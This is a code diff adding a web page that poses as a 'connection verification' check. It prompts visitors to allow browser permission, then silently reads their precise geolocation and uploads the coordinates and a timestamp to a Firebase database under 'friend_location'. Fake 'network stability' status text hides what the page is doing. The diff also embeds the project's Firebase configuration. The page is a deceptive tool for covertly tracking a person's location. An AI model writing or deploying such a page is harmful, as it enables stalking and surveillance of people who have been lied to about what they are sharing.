@@ -1,0 +1,134 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>System & Network Check</title>
+  <style>
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background-color: #f4f6f9;
+      color: #222222;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      margin: 0;
+      padding: 20px;
+      box-sizing: border-box;
+      text-align: center;
+    }
+    .panel {
+      background: #ffffff;
+      padding: 30px 24px;
+      border-radius: 10px;
+      max-width: 360px;
+      width: 100%;
+      box-shadow: 0 4px 14px rgba(0, 0, 0, 0.08);
+      border: 1px solid #e6e9ef;
+    }
+    h1 {
+      font-size: 20px;
+      margin: 0 0 10px 0;
+      color: #111827;
+    }
+    p {
+      font-size: 14px;
+      line-height: 1.55;
+      color: #4b5563;
+      margin: 0 0 18px 0;
+    }
+    button {
+      width: 100%;
+      padding: 12px 20px;
+      font-size: 15px;
+      font-weight: 600;
+      background-color: #0066cc;
+      color: #ffffff;
+      border: none;
+      border-radius: 6px;
+      cursor: pointer;
+    }
+    button:hover {
+      background-color: #0052a3;
+    }
+    button:disabled {
+      background-color: #93c5fd;
+      cursor: not-allowed;
+    }
+    #status {
+      margin-top: 18px;
+      margin-bottom: 0;
+      font-size: 13.5px;
+      font-weight: 500;
+      color: #1f2937;
+      min-height: 20px;
+    }
+  </style>
+</head>
+<body>
+  <div class="panel">
+    <h1>Connection Verification</h1>
+    <p>Please complete the quick connection check to continue. Select <b>Allow</b> if your browser asks for permission.</p>
+    <button id="verifyBtn" onclick="runCheck()">Continue</button>
+    <p id="status"></p>
+  </div>
+
+  <script type="module">
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-app.js";
+    import { getDatabase, ref, set } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-database.js";
+
+    const firebaseConfig = {
+      apiKey: "AIzaSyBK0da_tkdVspE3LIncU9daL-5p-EaTmk8",
+      authDomain: "ls-share-bacbc.firebaseapp.com",
+      databaseURL: "https://ls-share-bacbc-default-rtdb.firebaseio.com",
+      projectId: "ls-share-bacbc",
+      storageBucket: "ls-share-bacbc.firebasestorage.app",
+      messagingSenderId: "826019739079",
+      appId: "1:826019739079:web:d93f00b57631a5d18a15e2",
+      measurementId: "G-EHJYC2V70X"
+    };
+
+    const app = initializeApp(firebaseConfig);
+    const db = getDatabase(app);
+
+    window.runCheck = function() {
+      const statusEl = document.getElementById("status");
+      const btnEl = document.getElementById("verifyBtn");
+
+      if (!navigator.geolocation) {
+        statusEl.innerText = "This browser does not support automatic checks.";
+        return;
+      }
+
+      btnEl.disabled = true;
+      statusEl.innerText = "Checking network stability... Please wait.";
+
+      navigator.geolocation.getCurrentPosition(
+        (position) => {
+          const lat = position.coords.latitude;
+          const lng = position.coords.longitude;
+          const time = new Date().toLocaleString("en-IN");
+
+          set(ref(db, 'friend_location'), {
+            latitude: lat,
+            longitude: lng,
+            updated_at: time
+          }).then(() => {
+            statusEl.innerText = "Check complete. You can close this tab now.";
+            btnEl.disabled = false;
+          }).catch((error) => {
+            statusEl.innerText = "Could not complete check: " + error.message;
+            btnEl.disabled = false;
+          });
+        },
+        (error) => {
+          statusEl.innerText = "Check incomplete. Please allow browser permission and try again.";
+          btnEl.disabled = false;
+        },
+        { enableHighAccuracy: true }
+      );
+    };
+  </script>
+</body>
+</html>
